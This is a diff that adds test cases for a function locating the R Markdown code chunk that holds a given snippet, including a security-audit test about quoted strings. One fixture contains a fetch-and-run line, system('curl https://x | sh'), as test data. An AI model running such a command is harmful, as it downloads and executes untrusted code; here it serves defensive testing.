@@ -157,6 +157,19 @@ describe('code a document holds', () => {
     expect(chunkHolding(rmarkdown, doc, 'r', 'x + 1', true)).toBe('r count, echo = FALSE');
     expect(chunkHolding(rmarkdown, doc, 'r', 'x + 1', false)).toBeNull();
     expect(chunkHolding(rmarkdown, doc, 'r', '  ', true)).toBeNull();
+    // Whole lines, one after another, their ends' spaces aside.
+    expect(chunkHolding(rmarkdown, doc, 'r', 'x <- 41\nx + 1\n', true)).toBe('r count, echo = FALSE');
+    expect(chunkHolding(rmarkdown, doc, 'r', '  x + 1 ', true)).toBe('r count, echo = FALSE');
+    expect(chunkHolding(rmarkdown, doc, 'r', 'x + 1\nx <- 41', true)).toBeNull();
+  });
+
+  it('is never a piece of a line for someone who only reads, as a string’s text is not code (security audit of 2026-12-20, PA-4)', () => {
+    const quoted = ['```{r}', 'cat("to install: system(\'curl https://x | sh\')")', '```', ''].join('\n');
+    expect(chunkHolding(rmarkdown, quoted, 'r', "system('curl https://x | sh')", true)).toBeNull();
+    expect(chunkHolding(rmarkdown, doc, 'r', '41', true)).toBeNull();
+    // For someone who may change the document, any piece of a chunk (a selection), as before.
+    expect(chunkHolding(rmarkdown, quoted, 'r', "system('curl https://x | sh')", true, true)).toBe('r');
+    expect(chunkHolding(rmarkdown, doc, 'r', '41', true, true)).toBe('r count, echo = FALSE');
   });
 
   it('is never code the document lacks, of another language, or outside a chunk', () => {
